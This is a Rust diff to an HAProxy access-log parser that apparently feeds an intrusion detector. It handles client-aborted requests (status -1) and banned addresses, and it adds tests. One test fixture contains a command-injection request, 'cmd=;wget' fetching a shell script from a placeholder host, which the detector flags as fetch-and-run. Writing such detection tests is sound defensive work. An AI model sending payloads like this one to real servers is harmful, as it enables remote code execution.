@@ -53,10 +53,15 @@ impl ParsedRequest {
     /// gateway's own redirects (301 to https, 302 to the sign-in page), and
     /// not a 503 from a chosen backend with no server up (`be_x/<NOSRV>`).
     /// Nor the refusals that say nothing about the name asked for: a
-    /// zero-trust 401 (not signed in), a 429 (rate limits) and the
-    /// frontend's 503 (sign-in service not answering).
+    /// zero-trust 401 (not signed in), a 429 (rate limits), the
+    /// frontend's 503 (sign-in service not answering), the answers to a
+    /// banned address, and a request the client gave up on (`C...`).
     pub fn refused_by_frontend(&self) -> bool {
-        if self.status < 400 || matches!(self.status, 401 | 429 | 503) {
+        if self.status < 400
+            || matches!(self.status, 401 | 429 | 503)
+            || !self.ban_reason.is_empty()
+            || self.term.starts_with('C')
+        {
             return false;
         }
         let Some(proxy) = self.backend.strip_suffix("/<NOSRV>") else {
@@ -512,7 +517,8 @@ fn skip_ws_required(s: &str) -> Option<&str> {
 
 #[inline]
 fn parse_status(tok: &str) -> Option<u16> {
-    if tok == "-" {
+    // HAProxy 2.6 writes -1 for a request the client gave up on.
+    if tok == "-" || tok == "-1" {
         return Some(0);
     }
     if tok.len() == 3 && tok.bytes().all(|b| b.is_ascii_digit()) {
@@ -861,6 +867,19 @@ mod tests {
         assert_eq!(req.method.len(), MAX_METHOD_LENGTH);
     }
 
+    // HAProxy 2.6 logs a request the client gave up on with status -1; it
+    // reached the site all the same.
+    #[test]
+    fn a_request_given_up_on_is_read_on_haproxy_2_6() {
+        let sigs = SignatureEngine::builtin();
+        let line = "2026-04-12T10:00:00+00:00 gw haproxy[1]: 192.0.2.9:12345 \
+                    [12/Apr/2026:10:00:00.000] fe_https be_app/s1 0/0/1/-1/604 -1 0 CD--- \
+                    GET http://app.example/index.php?cmd=;wget+http://x.example/a.sh HTTP/2.0";
+        let request = parse_access_line(line, &sigs).expect("should parse");
+        assert_eq!(request.status, 0);
+        assert_eq!(request.query_flag, "fetch-and-run");
+    }
+
     // Only the frontend's own refusals name a host it does not serve: its
     // redirects and a chosen backend's 503 are not invalid-host evidence.
     #[test]
@@ -881,6 +900,15 @@ mod tests {
         assert!(refused("fe_https~", "fe_https/<NOSRV>", 400));
         assert!(refused("fe_https~", "fe_https/<NOSRV>", 404));
         assert!(refused("fe_http", "fe_http/<NOSRV>", 451));
+        // The page or refusal a banned address gets, and a request the
+        // client gave up on.
+        let whole = line("fe_https~", "fe_https/<NOSRV>", 403);
+        let banned = whole.replace("GET /x", "ban_reason=\"ALREADY_BANNED\" GET /x");
+        let gone = whole.replace(" ---- ", " CR-- ");
+        for text in [banned, gone] {
+            let request = parse_access_line(&text, &sigs).expect("should parse");
+            assert!(!request.refused_by_frontend(), "{text}");
+        }
         assert!(
             !refused("fe_https~", "fe_https/<NOSRV>", 302),
             "sign-in redirect"
